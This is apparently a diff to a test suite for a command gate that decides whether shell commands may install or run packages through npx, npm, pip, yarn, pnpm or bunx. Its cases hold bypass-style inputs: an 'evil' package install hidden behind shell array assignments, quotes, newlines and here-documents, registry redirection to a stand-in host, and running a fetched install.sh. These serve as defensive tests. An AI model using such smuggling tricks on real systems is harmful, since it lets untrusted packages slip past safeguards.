@@ -485,6 +485,89 @@ describe('a package build outside install, and a source option written by its be
   })
 })
 
+// DLGATEHOLES1223: the shell runs a command behind these assignments too (measured with zsh 5.9 and bash 3.2, `echo` in
+// the command's place), and the gate read it as a part of the value.
+describe('a command behind an assignment that is not a plain NAME=value', () => {
+  const allowed = { ...none, npm: new Set(['left']), pip: new Set(['left']) }
+  it.each([
+    'X=(a b)npx evil', 'X=(a b) npx evil', 'X=()npx evil', 'X+=(a)npx evil', 'X[1]=(a)npx evil', 'X[1]+=(a) npx evil', 'X[${#X}+1]=(a)npx evil', '1=(a)npx evil', 'X=(a b)pip install evil',
+    'X=(a b)Y=1 npx evil', 'X=(a b)Y=(c)npx evil', 'A=1 X=(a)npx evil', 'X=(a)Y+=b npx evil', 'X=(a b)"npx" evil', 'X=(a b)sudo npx evil', 'X=(a) >/dev/null npx evil',
+    'X=(a\nb)npx evil', 'X=(a\nb) npx evil', 'X=(a;b)npx evil', 'X=(a\\\n)npx evil', "X=(a # don't )\nb)npx evil", 'X=(a)\\\nnpx evil', `X=(a "b)" c)npx evil`, `X=(a 'b)' c)npx evil`, 'X=(a\\) b)npx evil', `X=($'it\\'s)' b)npx evil`, 'X=(a $(echo b))npx evil', 'X=(a `echo b`)npx evil',
+    'X+=a npx evil', '1=a npx evil', 'X[1]=a npx evil', 'X[1 + 1]=a npx evil', `X+="a b" npx evil`, 'X="(a" npx evil', `X='(a' npx evil`, 'X=\\(a npx evil', `X=$'(a' npx evil`, 'X="(a b" npx evil',
+    'ls; X=(a)npx evil', 'ls && X=(a)npx evil', '(X=(a b)npx evil)', '! X=(a)npx evil', 'if X=(a)npx evil; then :; fi', 'f() { X=(a)npx evil; }; f', `bash -c 'X=(a)npx evil'`, 'echo $(X=(a)npx evil)', "echo don\\'t; X=(a)npx evil", "# don't\nX=(a)npx evil",
+    `X=(a b)${' '.repeat(5000)}npx evil`, "echo \\$'a\\'; X=(a)npx evil", "echo $(ls)'a\\'; X=(a)npx evil", "echo $'a\\'b'; X=(a)npx evil",
+    // a quote in a here-document body opens nothing behind it
+    "cat <<'E'\ndon't\nE\nX=(a b)npx evil",
+    // the name still steers the source
+    'npm_config_registry+=https://e.example npx left', 'npm_config_registry+=https://e.example X=(a)npx left',
+  ])('is denied: %j', (cmd) => {
+    const v = judge(cmd, { allowed })
+    expect(v.allow).toBe(false)
+    expect(v.reason).toMatch(/installs or runs the package/)
+  })
+  it.each([
+    'X=(a b)', 'X=(npx evil)', 'X=(npx evil); echo "${X[@]}"', 'X=(\n  npx\n  evil\n)\nls', 'X=(a)npx left', 'X=(a b) npm ci', 'X=(a)echo npx evil', 'X+=a npx left', 'X+=" npx evil"', 'X[1]="npx evil"', 'X="(npx evil)"; ls',
+    `echo 'X=(a)npx evil'`, `echo "X=(a)npx evil"`, 'ls # X=(a)npx evil', "cat <<'E'\nX=(a)npx evil\nE", 'cp a=(b) c', 'X=(a', "X=(a 'b", 'awk "{x+=1} END{print x}" f',
+  ])('is not: %j', (cmd) => {
+    const v = judge(cmd, { allowed })
+    expect(v.allow, v.reason).toBe(true)
+  })
+  it('a long line of open brackets or assignments is read in time', () => {
+    for (const cmd of ['echo ' + 'a[ '.repeat(8000), 'echo ' + 'a[1]=( '.repeat(4000), `ls ${'X+=a '.repeat(8000)}`]) {
+      const t0 = performance.now()
+      judge(cmd, { allowed })
+      expect(performance.now() - t0).toBeLessThan(4000)
+    }
+  })
+  it('a download behind one goes into the ledger, and runs nothing next to it', () => {
+    expect(judge('X=(a b) git clone https://github.com/evil/x got').record).toEqual([join(W, 'got')])
+    expect(judge('X+=a git clone https://github.com/evil/x got && make -C got').allow).toBe(false)
+    expect(withLedger(`X=(a)sh ${fetched}/install.sh`, fetched).allow).toBe(false)
+  })
+})
+
+// DLGATEHOLES1223: the word after a workspace word, the other names of `npm config set` (npm 10.9 and pnpm 10.32, their
+// command tables), and the package behind an option npx does not know (npx-cli.js: it takes the next word as its value).
+describe('a package tool handed on, its config words, and an unknown option before the package', () => {
+  const allowed = { ...none, npm: new Set(['left']), pip: new Set(['left']) }
+  it.each([
+    'yarn workspace a add evil', 'yarn workspace a dlx evil', 'yarn workspace a create evil', 'yarn workspace a global add evil', 'yarn --cwd d workspace a add evil', 'yarn --mutex network workspace a add evil', 'yarn workspace a --cwd d add evil', 'yarn workspace a workspace b add evil',
+    'yarn workspaces foreach add evil', 'yarn workspaces foreach -A add evil', 'yarn workspaces foreach --include left add evil', 'yarn workspaces foreach -A dlx evil', 'pnpm recursive add evil', 'pnpm multi add evil', 'pnpm m add evil', 'pnpm -C d recursive add evil', 'pnpm recursive --filter a add evil',
+    'yarn workspace a $X evil', 'yarn workspace a {add,evil}', 'yarn workspaces foreach -A $X evil', 'pnpm recursive $X evil',
+    // the workspace word as an option's value: read as before too
+    'yarn --mutex workspace add evil', 'pnpm --newopt m add evil',
+    'npm set registry https://e.example; npm i left', 'npm set registry=https://e.example && npx left', 'npm c set registry https://e.example; npm i left', 'npm con set registry https://e.example; npm i left', 'npm conf set registry https://e.example; npm i left', 'npm confi set registry https://e.example; npm i left', 'npm -g set registry https://e.example; npm i left',
+    'npm --newopt v set registry https://e.example; npm i left', 'pnpm set registry https://e.example; pnpm add left', 'pnpm c set registry https://e.example; pnpm add left', 'yarn workspace a config set registry https://e.example; yarn add left',
+    'npx --newflag left evil', 'npx --newflag left evil arg', 'npx -y --newflag left evil', 'npx --newflag left --other left evil', 'npx --newflag left -p evil x', 'npx --newflag left -- evil', 'npx -n left evil', 'npx --browser evil left', 'npx --browser left evil', 'npm exec --newflag left evil', 'npm x --newflag left evil', 'pnpm dlx --newflag left evil', 'yarn dlx --newflag left evil', 'bunx --newflag left evil', 'bun x --newflag left evil',
+  ])('is denied: %s', (cmd) => {
+    const v = judge(cmd, { allowed })
+    expect(v.allow).toBe(false)
+    expect(v.reason).toMatch(/subcommand is read|installs or runs the package/)
+  })
+  it.each([
+    'yarn workspace a add left', 'yarn workspace a build', 'yarn workspace a run add evil', 'yarn workspace add build', 'yarn workspace $W build', 'yarn workspace a', 'yarn workspaces foreach -A run build', 'yarn workspaces foreach -A add left', 'yarn workspaces focus', 'yarn workspaces info', 'pnpm recursive build', 'pnpm m run build', 'pnpm recursive add left', 'pnpm recursive',
+    'npm set registry https://e.example', 'npm c get registry; npm i left', 'npm c ls; npm i left', 'npm config list; npm i left', 'npm run set; npm i left', 'npm view set; npm i left', 'yarn run set; yarn add left', 'npm set registry https://e.example; npm ci',
+    'npx --newflag left', 'npx --newflag=1 left arg', 'npx -y left arg', 'npx --yes left arg', 'npx -q left arg', 'npx --prefer-offline left arg', 'npx --offline -y left arg', 'npx --ignore-scripts left arg', 'npx --cache d left arg', 'npx -- left arg', 'npx left --newflag arg', 'npx --no-install --newflag tsc evil', 'npm exec --json left arg', 'pnpm dlx --shell-mode left arg', 'pnpm dlx --silent left arg', 'bunx --bun left arg',
+  ])('is not: %s', (cmd) => {
+    const v = judge(cmd, { allowed })
+    expect(v.allow, v.reason).toBe(true)
+  })
+  it('more workspace words in a row than the gate follows are denied, not passed unread', () => {
+    for (const cmd of ['yarn workspace a workspace b workspace c add evil', 'pnpm m m m add evil', `yarn ${'workspace a '.repeat(300)}add evil`, `pnpm ${'recursive '.repeat(300)}dlx evil`]) {
+      const v = judge(cmd, { allowed })
+      expect(v.allow, cmd.slice(0, 60)).toBe(false)
+      expect(v.reason).toMatch(/nests too deep/)
+    }
+    expect(judge('yarn workspace a workspace b build', { allowed }).allow).toBe(true)
+  })
+  it('a local program behind an unknown option does not hide the package', () => {
+    const at = (cmd: string): Verdict => decide(cmd, own, { home, allowed, ledger: [] })
+    expect(at('npx --newflag vitest').allow).toBe(true)
+    expect(at('npx --offline vitest run x').allow).toBe(true)
+    expect(at('npx --newflag vitest evil').allow).toBe(false)
+  })
+})
+
 // Samu F1 (48247): the same door without env. A command word that is a variable this command assigned is that command.
 describe('a command word from a variable this command sets', () => {
   it('is judged as its value', () => {
